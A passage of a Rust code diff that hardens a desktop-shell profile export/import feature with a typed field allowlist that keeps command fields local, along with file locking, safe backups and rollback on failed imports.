@@ -4,12 +4,18 @@
 //! configurations under `<config_root>/nfua/` into a single sanitized JSON snapshot
 //! (`NfuaPortableProfile`, `schema_version = 1`), strictly allowlisted to UI/shell
 //! configs with zero secrets/tokens/passwords/cookies/SSH keys.
+//!
+//! Inside each allowlisted file only a typed list of portable fields travels (see
+//! `section_schema`). Fields that start programs (taskbar shutdown/restart overrides, pinned
+//! taskbar entries, desktop click commands) are never exported, and an import always keeps
+//! their local values.
 
 use std::collections::BTreeMap;
 use std::env;
 use std::fs::{self, File, OpenOptions};
 use std::io::{self, Read, Write};
-use std::os::unix::fs::{OpenOptionsExt, PermissionsExt};
+use std::os::fd::AsRawFd;
+use std::os::unix::fs::{MetadataExt, OpenOptionsExt, PermissionsExt};
 use std::path::{Component, Path, PathBuf};
 use std::process::{Command, Stdio};
 use std::sync::atomic::{AtomicU64, Ordering};
@@ -75,8 +81,582 @@ pub const EXECUTABLE_SECTIONS: &[&str] = &[
     "keybinder/remaps.json",
 ];
 
-/// Executable shell-command keys inside `desktop/config.json` (`nfua-desktop` runs `sh -c` on them).
-const DESKTOP_EXEC_KEYS: &[&str] = &["middle_click", "display_settings"];
+/// Shape of one portable setting.
+///
+/// Every section that may travel in a profile has a typed field list ([`section_schema`]).
+/// Keys that are not listed are never exported and never imported. Fields marked [`Ty::Local`]
+/// start programs (or point at machine-local launchers) and always keep the value of the
+/// computer the profile is imported on.
+#[derive(Clone, Copy, Debug)]
+enum Ty {
+    Bool,
+    Num,
+    Str,
+    /// Bool, number, string or null.
+    Scalar,
+    /// Array of strings.
+    StrList,
+    /// Array of bools / numbers / strings / nulls.
+    ScalarList,
+    /// Array of bare application IDs (no path, no spaces).
+    IdList,
+    Obj(&'static [(&'static str, Ty)]),
+    /// Object with free-form keys (sensitive-looking keys are dropped).
+    Map(&'static Ty),
+    List(&'static Ty),
+    OneOf(&'static [Ty]),
+    /// Command / launcher field: never exported, never imported, the local value is kept.
+    Local,
+}
+
+const MAX_STR_BYTES: usize = 4096;
+const MAX_LIST_LEN: usize = 4096;
+
+const FRAME_LOOK_FIELDS: &[(&str, Ty)] = &[
+    ("corner_radius", Ty::Num),
+    ("button_side", Ty::Str),
+    ("button_style", Ty::Str),
+    ("title_alignment", Ty::Str),
+    ("accent_border", Ty::Scalar),
+    ("accent_surfaces", Ty::Scalar),
+    ("show_app_icon", Ty::Scalar),
+    ("title_follow_accent", Ty::Scalar),
+    ("window_physics", Ty::Scalar),
+    ("title_active", Ty::Scalar),
+    ("title_inactive", Ty::Scalar),
+    ("title_height", Ty::Num),
+    ("border", Ty::Num),
+    ("border_color", Ty::Scalar),
+    ("text_active", Ty::Scalar),
+    ("text_inactive", Ty::Scalar),
+    ("close_hover", Ty::Scalar),
+    ("close_pressed", Ty::Scalar),
+    ("button_layout", Ty::Scalar),
+    ("accent_color", Ty::Scalar),
+    ("title_font", Ty::Str),
+    ("title_font_size", Ty::Num),
+    ("title_font_bold", Ty::Scalar),
+];
+
+const WM_FIELDS: &[(&str, Ty)] = &[
+    ("focus_mode", Ty::Str),
+    ("selective_composite_backend", Ty::Str),
+    ("selective_composite_auto", Ty::Bool),
+    ("selective_composite_classes", Ty::StrList),
+    ("zone_preset", Ty::Str),
+    ("titlebar_height", Ty::Num),
+    ("workspaces", Ty::Num),
+    ("snap_gap_px", Ty::Num),
+    ("edge_magnet_px", Ty::Num),
+    ("edge_snap", Ty::Bool),
+    ("snap_assist", Ty::Bool),
+    ("snap_bar", Ty::Bool),
+    ("snap_layouts_hover", Ty::Bool),
+    ("snap_resize_adjacent", Ty::Bool),
+    ("shift_zones", Ty::Bool),
+    ("vertical_stretch", Ty::Bool),
+    ("window_memory", Ty::Bool),
+    ("alt_drag", Ty::Bool),
+    ("key_bindings", Ty::Bool),
+    ("raw_input_hooks", Ty::Bool),
+    // Frame look keys fall back to `wm/config.json` as well.
+    ("corner_radius", Ty::Num),
+    ("button_side", Ty::Str),
+    ("button_style", Ty::Str),
+    ("title_alignment", Ty::Str),
+    ("accent_border", Ty::Scalar),
+    ("accent_surfaces", Ty::Scalar),
+    ("show_app_icon", Ty::Scalar),
+    ("title_follow_accent", Ty::Scalar),
+    ("window_physics", Ty::Scalar),
+    ("title_active", Ty::Scalar),
+];
+
+const REGION_FIELDS: &[(&str, Ty)] = &[
+    ("clock", Ty::Scalar),
+    ("week_start", Ty::Scalar),
+    ("country", Ty::Str),
+    ("date_format", Ty::Str),
+    ("date_short", Ty::Str),
+    ("time_format", Ty::Str),
+    ("time_short", Ty::Str),
+    ("units", Ty::Str),
+    ("numbers", Ty::Str),
+    ("dates", Ty::Str),
+    ("decimal", Ty::Str),
+    ("group", Ty::Str),
+    ("thousands_sep", Ty::Str),
+    ("display_language", Ty::Str),
+];
+
+const THEME_FIELDS: &[(&str, Ty)] = &[
+    ("apps", Ty::Str),
+    ("shell", Ty::Str),
+    ("mode", Ty::Str),
+    ("accent", Ty::Str),
+    ("ui_style", Ty::Str),
+    ("app_ui_styles", Ty::Map(&Ty::Str)),
+    ("modern_palette", Ty::Str),
+    ("modern_colors", Ty::Map(&Ty::Str)),
+    ("active_preset", Ty::Str),
+    ("taskbar_bg", Ty::Scalar),
+    ("taskbar_color", Ty::Scalar),
+    ("corner_style", Ty::Str),
+];
+
+const FONT_ROLE: Ty = Ty::OneOf(&[Ty::Str, Ty::Obj(&[("family", Ty::Str)])]);
+
+const TASKBAR_FIELDS: &[(&str, Ty)] = &[
+    ("style", Ty::Str),
+    ("alignment", Ty::Str),
+    ("size", Ty::Str),
+    ("edge", Ty::Str),
+    ("rows", Ty::Num),
+    ("vertical_width", Ty::Num),
+    ("height", Ty::Num),
+    ("locked", Ty::Bool),
+    ("autohide", Ty::Bool),
+    ("hard_edge", Ty::Bool),
+    ("accent", Ty::Bool),
+    ("small_buttons", Ty::Bool),
+    ("items", Ty::StrList),
+    // Pinned entries are launched (a path or a bare program name runs as is).
+    ("pinned", Ty::Local),
+    ("taskbar_bg", Ty::Scalar),
+    ("taskbar_color", Ty::Scalar),
+    (
+        "search",
+        Ty::Obj(&[
+            ("mode", Ty::Str),
+            ("box_width", Ty::Num),
+            ("box_text", Ty::Str),
+        ]),
+    ),
+    ("taskview", Ty::Obj(&[("shown", Ty::Bool)])),
+    (
+        "tasks",
+        Ty::Obj(&[
+            ("pinned", Ty::Local),
+            ("combine", Ty::Str),
+            ("indicator", Ty::Str),
+            ("running_style", Ty::Str),
+            ("middle_click", Ty::Str),
+            ("badges", Ty::Bool),
+            ("this_workspace_only", Ty::Bool),
+            ("super_number_keys", Ty::Bool),
+            ("hover_list", Ty::Bool),
+            ("previews", Ty::Bool),
+            (
+                "wall",
+                Ty::OneOf(&[Ty::Bool, Ty::Obj(&[("grace_ms", Ty::Num)])]),
+            ),
+            ("hover_delay_ms", Ty::Num),
+            ("hover_hide_ms", Ty::Num),
+            ("spring_ms", Ty::Num),
+            ("drag_threshold", Ty::Num),
+            ("wall_grace_ms", Ty::Num),
+            ("gap", Ty::Num),
+            ("icon_size", Ty::Num),
+        ]),
+    ),
+    (
+        "start",
+        Ty::Obj(&[
+            ("logo", Ty::Scalar),
+            ("width", Ty::Num),
+            ("tooltip", Ty::Str),
+            ("glow_colour", Ty::Str),
+            ("glow_strength", Ty::Num),
+            ("glow_pulse", Ty::Bool),
+            ("preset_glow", Ty::Bool),
+            ("hover_effect", Ty::Str),
+            ("logo_pattern", Ty::Str),
+            ("logo_colours", Ty::Str),
+            ("logo_effects", Ty::Bool),
+            ("logo_low_contrast", Ty::Str),
+            ("logo_privacy", Ty::Bool),
+            ("logo_camera", Ty::Bool),
+            ("logo_clock", Ty::Bool),
+            ("logo_clock_centre", Ty::Str),
+            ("logo_clock_done", Ty::StrList),
+            ("logo_clock_step", Ty::Num),
+            ("logo_clock_tick", Ty::Str),
+            ("logo_gap", Ty::Num),
+            ("logo_off", Ty::Scalar),
+            ("clock_file", Ty::Str),
+            (
+                "logo_rules",
+                Ty::List(&Ty::Obj(&[
+                    ("trigger", Ty::Str),
+                    ("state", Ty::Str),
+                    ("ignore", Ty::StrList),
+                    ("path", Ty::Str),
+                    ("key", Ty::Str),
+                ])),
+            ),
+            (
+                "logo_states",
+                Ty::Map(&Ty::Map(&Ty::OneOf(&[Ty::Scalar, Ty::ScalarList, Ty::StrList]))),
+            ),
+        ]),
+    ),
+    ("colors", Ty::Map(&Ty::Scalar)),
+    (
+        "tray",
+        Ty::Obj(&[
+            ("show_all", Ty::Bool),
+            ("new_icons", Ty::Str),
+            ("shown", Ty::StrList),
+            ("order", Ty::StrList),
+            ("pitch", Ty::Num),
+            ("icon_size", Ty::Num),
+        ]),
+    ),
+    ("peek", Ty::Obj(&[("use_peek", Ty::Bool), ("width", Ty::Num)])),
+    (
+        "drives",
+        Ty::Obj(&[("enabled", Ty::Bool), ("autoplay", Ty::Str)]),
+    ),
+    (
+        "volume",
+        Ty::Obj(&[
+            ("step", Ty::Num),
+            ("boost_max", Ty::Num),
+            ("media_keys", Ty::Bool),
+            ("osd", Ty::Bool),
+            ("max", Ty::Num),
+        ]),
+    ),
+    (
+        "clock",
+        Ty::Obj(&[
+            ("time", Ty::Str),
+            ("date", Ty::Str),
+            ("week_start", Ty::Scalar),
+            ("seconds", Ty::Bool),
+        ]),
+    ),
+    (
+        "solarclock",
+        Ty::Obj(&[
+            ("lat", Ty::Scalar),
+            ("lon", Ty::Scalar),
+            ("refresh", Ty::Num),
+            ("sky_width", Ty::Num),
+            ("sky_height", Ty::Num),
+        ]),
+    ),
+    ("system_icons", Ty::Map(&Ty::Bool)),
+    ("battery", Ty::Obj(&[("show_percent", Ty::Bool)])),
+    ("layout", Ty::Obj(&[("labels", Ty::Map(&Ty::Str))])),
+    // Shutdown / restart command overrides are run by the Ctrl+Alt+Del screen.
+    ("power", Ty::Obj(&[("shutdown", Ty::Local), ("restart", Ty::Local)])),
+];
+
+const DESKTOP_FIELDS: &[(&str, Ty)] = &[
+    (
+        "wallpaper",
+        Ty::Obj(&[
+            ("mode", Ty::Str),
+            ("style", Ty::Str),
+            ("image", Ty::Str),
+            ("color", Ty::Str),
+            (
+                "slideshow",
+                Ty::Obj(&[
+                    ("folder", Ty::Str),
+                    ("interval_min", Ty::Num),
+                    ("shuffle", Ty::Bool),
+                ]),
+            ),
+            ("live", Ty::Str),
+            ("live_fps", Ty::Num),
+            ("live_speed", Ty::Num),
+            ("live_color", Ty::Str),
+            ("pause_on_covered", Ty::Bool),
+            ("pause_on_battery", Ty::Bool),
+            ("pause_in_games", Ty::Bool),
+            ("solar_orbits", Ty::Bool),
+            ("solar_asteroids", Ty::Bool),
+        ]),
+    ),
+    ("wallpaper_hue_shift", Ty::Str),
+    ("wallpaper_history", Ty::StrList),
+    (
+        "screensaver",
+        Ty::Obj(&[("minutes", Ty::Num), ("scene", Ty::Str)]),
+    ),
+    ("special", Ty::Map(&Ty::Bool)),
+    ("special_names", Ty::Map(&Ty::Str)),
+    ("show_icons", Ty::Bool),
+    ("auto_arrange", Ty::Bool),
+    ("align_to_grid", Ty::Bool),
+    ("hide_duplicates", Ty::Bool),
+    ("thumbnails", Ty::Bool),
+    ("drop_text", Ty::Bool),
+    ("shortcut_arrow", Ty::Bool),
+    ("single_click", Ty::Bool),
+    ("icon_size", Ty::Num),
+    ("sort", Ty::ScalarList),
+    ("margin", Ty::ScalarList),
+    ("grid", Ty::Map(&Ty::ScalarList)),
+    (
+        "label",
+        Ty::Obj(&[
+            ("font", Ty::Str),
+            ("size_pt", Ty::Scalar),
+            ("smooth", Ty::Bool),
+            ("shadow", Ty::Bool),
+            ("lines", Ty::Num),
+            ("line_height", Ty::Num),
+            ("letter_spacing", Ty::Num),
+        ]),
+    ),
+    // The desktop folder shows (and double-click runs) launchers of this computer.
+    ("desktop_dir", Ty::Local),
+    // `nfua-desktop` runs these through `sh -c`.
+    ("middle_click", Ty::Local),
+    ("display_settings", Ty::Local),
+];
+
+const STARTMENU_FIELDS: &[(&str, Ty)] = &[
+    ("layout", Ty::Str),
+    ("left_theme", Ty::Str),
+    ("category_icons", Ty::Scalar),
+    ("size_preset", Ty::Str),
+    ("size", Ty::Str),
+    ("font_role", Ty::Str),
+    ("power_button", Ty::Str),
+    ("modern_show_recent", Ty::Bool),
+    ("show_recent", Ty::Bool),
+    ("hover_ms", Ty::Num),
+    ("home_max", Ty::Num),
+    ("home_rows", Ty::Num),
+    ("recent_count", Ty::Num),
+    ("width", Ty::Num),
+    ("right_width", Ty::Num),
+    ("height", Ty::Num),
+    ("row_height", Ty::Num),
+    ("icon_size", Ty::Num),
+    ("font_px", Ty::Num),
+    // Installed-app IDs only; the Start menu looks them up in its own catalog.
+    ("pinned", Ty::IdList),
+    ("hidden", Ty::IdList),
+    ("all_order", Ty::IdList),
+    (
+        "pinned_folders",
+        Ty::List(&Ty::Obj(&[
+            ("id", Ty::Str),
+            ("name", Ty::Str),
+            ("apps", Ty::IdList),
+        ])),
+    ),
+    ("folder_order", Ty::Map(&Ty::IdList)),
+];
+
+/// Typed field list of a portable section; `None` means nothing in it travels.
+fn section_schema(section: &str) -> Option<&'static [(&'static str, Ty)]> {
+    Some(match section {
+        "shell/theme.json" => THEME_FIELDS,
+        "shell/fonts.json" => &[
+            ("smoothing", Ty::Scalar),
+            ("hinting", Ty::Scalar),
+            ("ui_size", Ty::Scalar),
+        ],
+        "shell/font-roles.json" => &[
+            ("ui", FONT_ROLE),
+            ("mono", FONT_ROLE),
+            ("serif", FONT_ROLE),
+            ("symbol", FONT_ROLE),
+            ("title", FONT_ROLE),
+            ("heading", FONT_ROLE),
+        ],
+        "shell/region.json" | "region.json" => REGION_FIELDS,
+        "shell/scale.json" => &[("scale", Ty::Scalar)],
+        "frames/config.json" => FRAME_LOOK_FIELDS,
+        "desktop/config.json" => DESKTOP_FIELDS,
+        "taskbar/config.json" => TASKBAR_FIELDS,
+        "startmenu/config.json" => STARTMENU_FIELDS,
+        "wm/config.json" => WM_FIELDS,
+        "wm/window-memory.json" => &[(
+            "windows",
+            Ty::Map(&Ty::Obj(&[
+                ("x", Ty::Num),
+                ("y", Ty::Num),
+                ("w", Ty::Num),
+                ("h", Ty::Num),
+                ("used", Ty::Num),
+            ])),
+        )],
+        "locale.json" => &[
+            ("locale", Ty::Str),
+            ("language", Ty::Str),
+            ("code", Ty::Str),
+        ],
+        "session/keyboard.json" => &[
+            ("layouts", Ty::OneOf(&[Ty::StrList, Ty::Str])),
+            ("variants", Ty::OneOf(&[Ty::StrList, Ty::Str])),
+            ("options", Ty::OneOf(&[Ty::StrList, Ty::Str])),
+            ("model", Ty::Str),
+            ("switch", Ty::Str),
+        ],
+        "keybinder/look.json" => &[("theme", Ty::Str)],
+        "settings/display-sync.json" => &[("pin_fastest_sync", Ty::Bool)],
+        _ => return None,
+    })
+}
+
+fn field_ty(fields: &[(&str, Ty)], key: &str) -> Option<Ty> {
+    fields.iter().find(|(n, _)| *n == key).map(|(_, t)| *t)
+}
+
+fn is_safe_app_id(s: &str) -> bool {
+    !s.is_empty()
+        && s.len() <= 255
+        && s != "."
+        && s != ".."
+        && s
+            .chars()
+            .all(|c| c.is_ascii_alphanumeric() || matches!(c, '.' | '_' | '-' | '+' | '@'))
+}
+
+fn filter_list(arr: &Value, keep: impl Fn(&Value) -> bool) -> Option<Value> {
+    let a = arr.as_array()?;
+    Some(Value::Array(
+        a.iter()
+            .filter(|v| keep(v))
+            .take(MAX_LIST_LEN)
+            .cloned()
+            .collect(),
+    ))
+}
+
+fn is_plain_scalar(v: &Value) -> bool {
+    match v {
+        Value::String(s) => s.len() <= MAX_STR_BYTES,
+        Value::Bool(_) | Value::Number(_) | Value::Null => true,
+        _ => false,
+    }
+}
+
+/// Keep only the portable, well-typed part of `v`.
+fn portable_value(ty: Ty, v: &Value) -> Option<Value> {
+    match ty {
+        Ty::Local => None,
+        Ty::Bool => v.is_boolean().then(|| v.clone()),
+        Ty::Num => v.is_number().then(|| v.clone()),
+        Ty::Str => v
+            .as_str()
+            .filter(|s| s.len() <= MAX_STR_BYTES)
+            .map(|_| v.clone()),
+        Ty::Scalar => is_plain_scalar(v).then(|| v.clone()),
+        Ty::StrList => filter_list(v, |e| e.as_str().is_some_and(|s| s.len() <= MAX_STR_BYTES)),
+        Ty::ScalarList => filter_list(v, is_plain_scalar),
+        Ty::IdList => filter_list(v, |e| e.as_str().is_some_and(is_safe_app_id)),
+        Ty::Obj(fields) => portable_object(fields, v),
+        Ty::Map(inner) => {
+            let m = v.as_object()?;
+            let mut out = Map::new();
+            for (k, child) in m {
+                if k.is_empty() || k.len() > 255 || is_sensitive_map_key(k) {
+                    continue;
+                }
+                if let Some(c) = portable_value(*inner, child) {
+                    out.insert(k.clone(), c);
+                }
+            }
+            Some(Value::Object(out))
+        }
+        Ty::List(inner) => {
+            let a = v.as_array()?;
+            Some(Value::Array(
+                a.iter()
+                    .filter_map(|e| portable_value(*inner, e))
+                    .take(MAX_LIST_LEN)
+                    .collect(),
+            ))
+        }
+        Ty::OneOf(options) => options.iter().find_map(|t| portable_value(*t, v)),
+    }
+}
+
+fn portable_object(fields: &[(&str, Ty)], v: &Value) -> Option<Value> {
+    let m = v.as_object()?;
+    let mut out = Map::new();
+    for (k, child) in m {
+        let Some(ty) = field_ty(fields, k) else {
+            continue;
+        };
+        match portable_value(ty, child) {
+            // A group left empty (only command fields in it) is not carried at all.
+            Some(Value::Object(m)) if m.is_empty() => {}
+            Some(c) => {
+                out.insert(k.clone(), c);
+            }
+            None => {}
+        }
+    }
+    Some(Value::Object(out))
+}
+
+/// The part of a local config that a profile never replaces: command fields and keys the
+/// profile format does not know.
+fn local_only_object(fields: &[(&str, Ty)], v: &Map<String, Value>) -> Map<String, Value> {
+    let mut out = Map::new();
+    for (k, child) in v {
+        match field_ty(fields, k) {
+            None | Some(Ty::Local) => {
+                out.insert(k.clone(), child.clone());
+            }
+            Some(Ty::Obj(sub)) => {
+                if let Some(obj) = child.as_object() {
+                    let rest = local_only_object(sub, obj);
+                    if !rest.is_empty() {
+                        out.insert(k.clone(), Value::Object(rest));
+                    }
+                }
+            }
+            Some(_) => {}
+        }
+    }
+    out
+}
+
+fn deep_merge(base: &mut Map<String, Value>, add: Map<String, Value>) {
+    for (k, v) in add {
+        match (base.get_mut(&k), v) {
+            (Some(Value::Object(dst)), Value::Object(src)) => deep_merge(dst, src),
+            (_, v) => {
+                base.insert(k, v);
+            }
+        }
+    }
+}
+
+/// Portable part of a section value, or `None` when nothing in it may travel.
+fn portable_section(section: &str, val: &Value) -> Option<Map<String, Value>> {
+    let fields = section_schema(section)?;
+    match portable_object(fields, val)? {
+        Value::Object(m) if !m.is_empty() => Some(m),
+        _ => None,
+    }
+}
+
+/// Final content of `section` after an import: the local command fields and unknown keys stay,
+/// every portable field comes from the profile.
+fn merged_section(
+    section: &str,
+    local: Option<&Value>,
+    portable: Map<String, Value>,
+) -> Map<String, Value> {
+    let fields = section_schema(section).unwrap_or(&[]);
+    let mut out = local
+        .and_then(Value::as_object)
+        .map(|m| local_only_object(fields, m))
+        .unwrap_or_default();
+    deep_merge(&mut out, portable);
+    out
+}
 
 const SENSITIVE_KEYS: &[&str] = &[
     "password",
@@ -156,51 +736,18 @@ fn is_sensitive_key(k: &str) -> bool {
     SENSITIVE_SUBSTRS.iter().any(|pat| lower.contains(pat))
 }
 
+/// Free-form map keys (colour slots, labels, window classes) that look like secrets are dropped;
+/// the two keypad colour slots of the modern palette are known to be harmless.
+fn is_sensitive_map_key(k: &str) -> bool {
+    !matches!(k, "key_num" | "key_op") && is_sensitive_key(k)
+}
+
 fn is_sensitive_value(s: &str) -> bool {
     let lower = s.trim().to_ascii_lowercase();
     lower.starts_with("bearer ")
         || lower.starts_with("authorization:")
         || lower.contains("bearer ")
         || lower.contains("-----begin ")
-}
-
-fn strip_desktop_exec_fields(val: &mut Value) {
-    match val {
-        Value::Object(map) => {
-            let drop_keys: Vec<String> = map
-                .keys()
-                .filter(|k| {
-                    let tail = k.rsplit('.').next().unwrap_or(k.as_str());
-                    DESKTOP_EXEC_KEYS.contains(&tail)
-                })
-                .cloned()
-                .collect();
-            for k in drop_keys {
-                map.remove(&k);
-            }
-            for child in map.values_mut() {
-                strip_desktop_exec_fields(child);
-            }
-        }
-        Value::Array(arr) => {
-            for item in arr {
-                strip_desktop_exec_fields(item);
-            }
-        }
-        _ => {}
-    }
-}
-
-/// Strip executable sections and command fields from profile configs so imported community
-/// profiles can never execute arbitrary shell commands or keybindings.
-fn strip_executable_from_section(section: &str, val: &mut Value) -> bool {
-    if EXECUTABLE_SECTIONS.contains(&section) {
-        return false;
-    }
-    if section == "desktop/config.json" {
-        strip_desktop_exec_fields(val);
-    }
-    true
 }
 
 /// Validate a section key from a portable profile against traversal, absolute paths,
@@ -311,9 +858,7 @@ fn sanitize_value_for_export(val: &mut Value, home_prefixes: &[String]) {
         Value::Object(map) => {
             let drop_keys: Vec<String> = map
                 .iter()
-                .filter(|(k, v)| {
-                    is_sensitive_key(k) || v.as_str().is_some_and(is_sensitive_value)
-                })
+                .filter(|(_, v)| v.as_str().is_some_and(is_sensitive_value))
                 .map(|(k, _)| k.clone())
                 .collect();
             for k in drop_keys {
@@ -352,14 +897,6 @@ fn expand_value_for_import(val: &mut Value, home_dir: &Path) {
                 }
             }
             Value::Object(map) => {
-                let drop_keys: Vec<String> = map
-                    .keys()
-                    .filter(|k| is_sensitive_key(k))
-                    .cloned()
-                    .collect();
-                for k in drop_keys {
-                    map.remove(&k);
-                }
                 for child in map.values_mut() {
                     rec(child, home_clean);
                 }
@@ -589,12 +1126,14 @@ fn collect_configs(config_root: &Path, home_dir: &Path) -> BTreeMap<String, Valu
         if trimmed.is_empty() {
             continue;
         }
-        let Ok(mut val) = serde_json::from_str::<Value>(trimmed) else {
+        let Ok(local) = serde_json::from_str::<Value>(trimmed) else {
             continue;
         };
-        if !strip_executable_from_section(rel, &mut val) {
+        // Only typed portable fields leave this computer; command fields never do.
+        let Some(portable) = portable_section(rel, &local) else {
             continue;
-        }
+        };
+        let mut val = Value::Object(portable);
         sanitize_value_for_export(&mut val, &prefixes);
         configs.insert(rel.to_string(), val);
     }
@@ -611,7 +1150,18 @@ pub fn inspect_local_profile(config_root: &Path, home_dir: &Path) -> ProfileSumm
 
 /// Export all allowlisted NFUA OS personality configs under `<config_root>/nfua/`
 /// into a single sanitized portable JSON profile at `out_path`.
+///
+/// Writing a file is a change on disk, so read-only mode refuses it.
 pub fn export_profile_from(
+    config_root: &Path,
+    home_dir: &Path,
+    out_path: &Path,
+) -> Result<ProfileSummary, String> {
+    safety::require()?;
+    write_profile_export(config_root, home_dir, out_path)
+}
+
+fn write_profile_export(
     config_root: &Path,
     home_dir: &Path,
     out_path: &Path,
@@ -715,9 +1265,10 @@ fn parse_and_validate_profile(in_path: &Path) -> Result<NfuaPortableProfile, Str
     for (k, v) in cfg_obj {
         validate_section_key(k)?;
         validate_json_strings(v)?;
-        let mut clean = v.clone();
-        if strip_executable_from_section(k, &mut clean) {
-            configs.insert(k.clone(), clean);
+        // Default-deny: only typed portable fields survive; command fields and unknown keys
+        // are dropped here, before anything is shown or written.
+        if let Some(portable) = portable_section(k, v) {
+            configs.insert(k.clone(), Value::Object(portable));
         }
     }
 
@@ -748,9 +1299,6 @@ pub fn dry_run_import_plan(
     let mut would_overwrite_with_bak: Vec<String> = Vec::new();
 
     for (rel, val) in &mut profile.configs {
-        if !strip_executable_from_section(rel, val) {
-            continue;
-        }
         expand_value_for_import(val, home_dir);
         let dst = nfua_root.join(rel);
         if fs::symlink_metadata(&dst).is_ok() {
@@ -788,11 +1336,14 @@ fn atomic_write_bytes(path: &Path, data: &[u8], mode: u32) -> io::Result<()> {
             .write(true)
             .create_new(true)
             .mode(0o600)
+            .custom_flags(libc::O_NOFOLLOW | libc::O_CLOEXEC)
             .open(&tmp)?;
         f.write_all(data)?;
         f.sync_all()?;
+        if mode != 0o600 {
+            f.set_permissions(fs::Permissions::from_mode(mode))?;
+        }
         drop(f);
-        fs::set_permissions(&tmp, fs::Permissions::from_mode(mode))?;
         fs::rename(&tmp, path)?;
         Ok(())
     })();
@@ -807,53 +1358,179 @@ fn atomic_write_bytes(path: &Path, data: &[u8], mode: u32) -> io::Result<()> {
     Ok(())
 }
 
-/// Validate and atomically import a portable profile into `<config_root>/nfua/`,
-/// expanding `~/` to `home_dir` and creating atomic `.bak` backups of any
-/// overwritten config files so every import is 100% reversible.
+/// One section of an import, fully prepared before anything is written.
+struct StagedSection {
+    rel: String,
+    dst: PathBuf,
+    /// Bytes and permission bits of the file this import replaces (`None`: a new file).
+    previous: Option<(Vec<u8>, u32)>,
+    text: String,
+    /// `<dst>.lock`, held from staging until the import is committed or rolled back.
+    _lock: File,
+}
+
+fn lock_section(dst: &Path) -> Result<File, String> {
+    // Same `<dst>.lock` as `nfua_common_rs::config::merge_write`.
+    let lock_path = PathBuf::from(format!("{}.lock", dst.display()));
+    let lock_file = OpenOptions::new()
+        .read(true)
+        .write(true)
+        .create(true)
+        .truncate(false)
+        .mode(0o600)
+        .custom_flags(libc::O_NOFOLLOW | libc::O_CLOEXEC)
+        .open(&lock_path)
+        .map_err(|e| format!("lock {}: {e}", lock_path.display()))?;
+    let lock_meta = lock_file
+        .metadata()
+        .map_err(|e| format!("lock {}: {e}", lock_path.display()))?;
+    if !lock_meta.file_type().is_file() || lock_meta.uid() != paths::effective_uid() {
+        return Err(format!("invalid lock file: {}", lock_path.display()));
+    }
+    if (lock_meta.permissions().mode() & 0o777) != 0o600 {
+        let _ = lock_file.set_permissions(fs::Permissions::from_mode(0o600));
+    }
+    if unsafe { libc::flock(lock_file.as_raw_fd(), libc::LOCK_EX) } != 0 {
+        return Err(format!(
+            "flock {}: {}",
+            lock_path.display(),
+            io::Error::last_os_error()
+        ));
+    }
+    Ok(lock_file)
+}
+
+/// Current bytes and mode of `dst`, `None` when it does not exist.
+fn read_existing(dst: &Path) -> Result<Option<(Vec<u8>, u32)>, String> {
+    let mut f = match OpenOptions::new()
+        .read(true)
+        .custom_flags(libc::O_NOFOLLOW | libc::O_NONBLOCK | libc::O_CLOEXEC)
+        .open(dst)
+    {
+        Ok(f) => f,
+        Err(e) if e.kind() == io::ErrorKind::NotFound => return Ok(None),
+        Err(e) => return Err(format!("read existing {}: {e}", dst.display())),
+    };
+    let meta = f
+        .metadata()
+        .map_err(|e| format!("read existing {}: {e}", dst.display()))?;
+    if !meta.is_file() {
+        return Err(format!(
+            "destination exists and is not a regular file: {}",
+            dst.display()
+        ));
+    }
+    let mut bytes = Vec::new();
+    std::io::Read::by_ref(&mut f)
+        .take(MAX_PROFILE_BYTES + 1)
+        .read_to_end(&mut bytes)
+        .map_err(|e| format!("read existing {}: {e}", dst.display()))?;
+    if bytes.len() as u64 > MAX_PROFILE_BYTES {
+        return Err(format!("existing config is too large: {}", dst.display()));
+    }
+    Ok(Some((bytes, meta.permissions().mode() & 0o777)))
+}
+
+/// Write `data` to a backup next to `dst` that did not exist before: `<dst>.bak` the first time,
+/// then `<dst>.bak.<stamp>` (plus `-N`). An earlier backup is never replaced.
+fn write_unique_backup(dst: &Path, data: &[u8], stamp: &str) -> io::Result<PathBuf> {
+    let folder = dst.parent().unwrap_or_else(|| Path::new("."));
+    let base = dst.file_name().and_then(|s| s.to_str()).unwrap_or("cfg");
+    let seq = BAK_TMP_SEQ.fetch_add(1, Ordering::Relaxed);
+    let tmp = folder.join(format!(".{base}.bak.tmp.{}.{seq}", std::process::id()));
+    let res = (|| -> io::Result<PathBuf> {
+        let mut f = OpenOptions::new()
+            .write(true)
+            .create_new(true)
+            .mode(0o600)
+            .custom_flags(libc::O_NOFOLLOW | libc::O_CLOEXEC)
+            .open(&tmp)?;
+        f.write_all(data)?;
+        f.sync_all()?;
+        drop(f);
+        for n in 0..1000u32 {
+            let name = match n {
+                0 => format!("{base}.bak"),
+                1 => format!("{base}.bak.{stamp}"),
+                _ => format!("{base}.bak.{stamp}-{n}"),
+            };
+            let cand = folder.join(name);
+            // `link` never replaces an existing name, unlike `rename`.
+            match fs::hard_link(&tmp, &cand) {
+                Ok(()) => return Ok(cand),
+                Err(e) if e.kind() == io::ErrorKind::AlreadyExists => continue,
+                Err(e) => return Err(e),
+            }
+        }
+        Err(io::Error::new(
+            io::ErrorKind::AlreadyExists,
+            "too many backups of this file",
+        ))
+    })();
+    let _ = fs::remove_file(&tmp);
+    if res.is_ok() {
+        if let Ok(dir) = File::open(folder) {
+            let _ = dir.sync_all();
+        }
+    }
+    res
+}
+
+#[cfg(test)]
+thread_local! {
+    /// Test hook: make the commit of the N-th staged section fail.
+    static FAIL_COMMIT_AT: std::cell::Cell<Option<usize>> = const { std::cell::Cell::new(None) };
+}
+
+fn commit_section(index: usize, st: &StagedSection) -> io::Result<()> {
+    #[cfg(test)]
+    if FAIL_COMMIT_AT.with(|c| c.get()) == Some(index) {
+        return Err(io::Error::other("injected write failure"));
+    }
+    let _ = index;
+    config::atomic_write_private(&st.dst, &st.text)
+}
+
+/// Put already committed sections back the way they were; returns the paths that could not be
+/// restored.
+fn roll_back(committed: &[StagedSection]) -> Vec<String> {
+    let mut failed = Vec::new();
+    for st in committed.iter().rev() {
+        let res = match &st.previous {
+            Some((bytes, mode)) => atomic_write_bytes(&st.dst, bytes, *mode),
+            None => match fs::remove_file(&st.dst) {
+                Err(e) if e.kind() != io::ErrorKind::NotFound => Err(e),
+                _ => Ok(()),
+            },
+        };
+        if res.is_err() {
+            failed.push(st.dst.display().to_string());
+        }
+    }
+    failed
+}
+
+/// Validate and import a portable profile into `<config_root>/nfua/`, expanding `~/` to
+/// `home_dir`.
+///
